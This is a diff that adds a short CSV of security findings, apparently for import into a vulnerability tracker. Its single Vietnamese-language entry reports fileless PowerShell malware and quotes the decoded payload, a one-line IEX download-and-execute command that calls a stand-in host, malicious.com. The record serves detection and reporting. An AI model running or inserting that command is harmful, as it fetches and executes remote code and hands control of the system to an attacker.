@@ -1,0 +1,5 @@
+Date,Title,CweId,Url,Severity,Description,Mitigation,Impact,References,Active,Verified
+2026-04-22,Phát hiện mã độc PowerShell (Fileless),114,http://localhost,Critical,"Hành vi nguy hiểm: IEX Execution, Remote Download, Base64 Obfuscation.
+
+Mã nguồn sau giải mã:
+IEX (New-Object Net.WebClient).DownloadString('http://malicious.com/payload.ps1')",Cần kiểm tra và vá mã nguồn ngay lập tức.,Kẻ tấn công có thể chiếm quyền điều khiển hệ thống.,N/A,True,False
